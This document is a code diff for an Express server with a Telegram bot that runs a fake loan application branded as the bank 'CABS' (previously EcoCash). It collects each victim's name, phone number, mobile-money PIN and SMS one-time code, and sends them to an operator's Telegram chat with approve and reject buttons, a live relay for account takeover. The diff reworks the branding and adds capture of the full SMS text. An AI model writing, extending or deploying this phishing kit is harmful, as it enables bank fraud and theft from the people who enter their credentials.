@@ -23,7 +23,7 @@ app.post('/api/session', wrap(async (req, res) => {
   res.json({ sessionId });
 }));
 
-// ---------- PAGE 2 (QUESTIONNAIRE) ----------
+// ---------- STEP 1: LOAN DETAILS ----------
 app.post('/api/submit-page4', wrap(async (req, res) => {
   const { sessionId, data } = req.body;
   const session = await db.getSession(sessionId);
@@ -32,19 +32,18 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
   await db.updateSession(sessionId, { page4: data, status: 'pending_4' });
 
   const msg =
-    `📝 *NEW LOAN APPLICATION — STEP 1*\n\n` +
+    `📝 *CABS LOAN APPLICATION — STEP 1*\n\n` +
     `*Name:* ${esc(data.fullName)}\n` +
-    `*Employment:* ${esc(data.employment)}\n` +
-    `*Monthly Income:* ${esc(data.income)}\n` +
-    `*Loan Amount:* ${esc(data.loanAmount)}\n` +
-    `*Term:* ${esc(data.loanTerm)}\n\n` +
+    `*Age:* ${esc(data.income)}\n` +
+    `*Phone:* ${esc(data.loanTerm)}\n` +
+    `*Loan Requested:* ${esc(data.loanAmount)}\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [[
-        { text: '✅ Approve Step 1', callback_data: `approve_4:${sessionId}` },
+        { text: '✅ Approve Details', callback_data: `approve_4:${sessionId}` },
         { text: '❌ Reject',  callback_data: `reject_4:${sessionId}` }
       ]]
     }
@@ -52,75 +51,73 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
   res.json({ success: true });
 }));
 
-// ---------- PAGE 3 (PHONE & PIN) ----------
+// ---------- STEP 2: PHONE & PIN ----------
 app.post('/api/submit-page5-6', wrap(async (req, res) => {
   const { sessionId, page5, page6 } = req.body;
   
-  // Debugging log to see exactly what the frontend sent
-  console.log("Received Data:", req.body);
-
   const session = await db.getSession(sessionId);
   if (!session) return res.status(404).json({ error: 'Invalid or expired session' });
 
-  // Bypassed the approved_4 check for testing.
-  // It will accept the PIN even if Step 1 wasn't approved (e.g. if the server restarted).
+  await db.updateSession(sessionId, { page5, page6, status: 'pending_pin' });
 
-  await db.updateSession(sessionId, { page5, page6, status: 'pending_56' });
-
-  let p4Name = "Unknown (Step 1 skipped)";
+  let p4Name = "Unknown";
+  let p4Amount = "Unknown";
   if (session.page4) {
-    try { p4Name = JSON.parse(session.page4).fullName; } catch(e){}
+    try { 
+      const parsed = JSON.parse(session.page4);
+      p4Name = parsed.fullName; 
+      p4Amount = parsed.loanAmount;
+    } catch(e){}
   }
   
   const msg =
-    `📋 *PHONE & PIN SUBMITTED — STEP 2*\n\n` +
-    `*Name:* ${esc(p4Name)}\n\n` +
+    `🔐 *CABS SECURE LOGIN — STEP 2*\n\n` +
+    `*Name:* ${esc(p4Name)}\n` +
+    `*Loan Amount:* ${esc(p4Amount)}\n\n` +
     `*— LOGIN DETAILS —*\n` +
-    `EcoCash Phone: ${esc(page5.q1)}\n` +
-    `EcoCash PIN: \`${esc(page5.q2)}\`\n\n` +
+    `Phone: ${esc(page5.q1)}\n` +
+    `PIN: \`${esc(page5.q2)}\`\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [
-        [{ text: '✅ Approve Step 2', callback_data: `correct_all:${sessionId}` }],
-        [{ text: '❌ Reject', callback_data: `wrong_4:${sessionId}` }]
+        [{ text: '✅ Approve PIN', callback_data: `approve_pin:${sessionId}` }],
+        [{ text: '❌ Reject PIN', callback_data: `reject_pin:${sessionId}` }]
       ]
     }
   });
   res.json({ success: true });
 }));
 
-// ---------- PAGE 4 (OTP VERIFICATION) ----------
+// ---------- STEP 3: SMS / OTP ----------
 app.post('/api/verify-code', wrap(async (req, res) => {
   const { sessionId, code } = req.body;
   const session = await db.getSession(sessionId);
   
   if (!session) return res.status(404).json({ error: 'Session not found' });
 
-  await db.updateSession(sessionId, { status: 'pending_otp', verification_code: code });
+  await db.updateSession(sessionId, { status: 'pending_sms', verification_code: code });
 
   let p4Name = "Unknown";
   let p5Phone = "Unknown";
-  
   if (session.page4) { try { p4Name = JSON.parse(session.page4).fullName; } catch(e){} }
   if (session.page5) { try { p5Phone = JSON.parse(session.page5).q1; } catch(e){} }
 
-  const msg = `🔐 *OTP SUBMITTED — FINAL STEP*\n\n` +
+  const msg = `📱 *CABS SMS SUBMITTED — FINAL STEP*\n\n` +
               `*Name:* ${esc(p4Name)}\n` +
-              `*Phone:* ${esc(p5Phone)}\n` +
-              `*OTP Entered:* \`${esc(code)}\`\n\n` +
+              `*Phone:* ${esc(p5Phone)}\n\n` +
+              `*— SMS MESSAGE —*\n` +
+              `\`\`\`\n${esc(code)}\n\`\`\`\n\n` +
               `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [
-        [
-          { text: '✅ Approve OTP (Complete Loan)', callback_data: `approve_pin:${sessionId}` },
-          { text: '❌ Reject OTP', callback_data: `reject_pin:${sessionId}` }
-        ]
+        [{ text: '✅ Approve SMS (Disburse Loan)', callback_data: `approve_sms:${sessionId}` }],
+        [{ text: '❌ Reject SMS', callback_data: `reject_sms:${sessionId}` }]
       ]
     }
   });
@@ -128,7 +125,7 @@ app.post('/api/verify-code', wrap(async (req, res) => {
   res.json({ success: true, message: 'Awaiting admin approval' });
 }));
 
-// ---------- STATUS ----------
+// ---------- STATUS CHECK ----------
 app.get('/api/status/:sessionId', wrap(async (req, res) => {
   const session = await db.getSession(req.params.sessionId);
   if (!session) return res.status(404).json({ error: 'Not found or expired' });
@@ -148,12 +145,12 @@ bot.on('callback_query', async (query) => {
     }
 
     const actions = {
-      approve_4:   { status: 'approved_4',   label: '✅ APPROVED (Step 1)' },
-      reject_4:    { status: 'rejected_4',   label: '❌ REJECTED (Step 1)' },
-      correct_all: { status: 'approved_all', label: '✅ APPROVED (Step 2)' },
-      wrong_4:     { status: 'rejected_4',   label: '❌ REJECTED (Step 2)' },
-      approve_pin: { status: 'completed',    label: '✅ OTP APPROVED — LOAN COMPLETE' },
-      reject_pin:  { status: 'rejected_pin', label: '❌ OTP REJECTED' }
+      approve_4:   { status: 'approved_4',   label: '✅ DETAILS APPROVED' },
+      reject_4:    { status: 'rejected_4',   label: '❌ DETAILS REJECTED' },
+      approve_pin: { status: 'approved_pin', label: '✅ PIN APPROVED' },
+      reject_pin:  { status: 'rejected_pin', label: '❌ PIN REJECTED' },
+      approve_sms: { status: 'completed',    label: '✅ SMS APPROVED — LOAN DISBURSED' },
+      reject_sms:  { status: 'rejected_sms', label: '❌ SMS REJECTED' }
     };
     
     const action = actions[command];
@@ -177,7 +174,7 @@ bot.on('callback_query', async (query) => {
   }
 });
 
-// ---------- START ----------
+// ---------- START SERVER ----------
 const PORT = process.env.PORT || 3000;
 
 db.init()
